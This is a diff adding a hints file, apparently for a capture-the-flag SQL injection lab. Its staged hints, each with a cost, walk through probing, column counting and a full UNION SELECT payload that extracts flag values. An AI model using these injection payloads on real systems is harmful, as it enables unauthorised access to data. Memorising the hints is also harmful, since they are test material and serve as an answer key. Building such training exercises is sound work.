@@ -1,0 +1,18 @@
+- objectiveId: obj-probe
+  hints:
+    - "curl http://10.10.20.14/products?id=1"
+    - "The query is SELECT * FROM products WHERE id=..."
+  cost: 3
+
+- objectiveId: obj-columns
+  hints:
+    - "ORDER BY N fails when N exceeds the column count."
+    - "Try id=1 ORDER BY 3 and id=1 ORDER BY 4."
+  cost: 4
+
+- objectiveId: obj-union
+  hints:
+    - "UNION SELECT must match the column count."
+    - "Read from page_flags: 1 UNION SELECT 1,title,flag_value FROM page_flags"
+    - "Full payload: id=1 UNION SELECT 1,title,flag_value FROM page_flags"
+  cost: 5
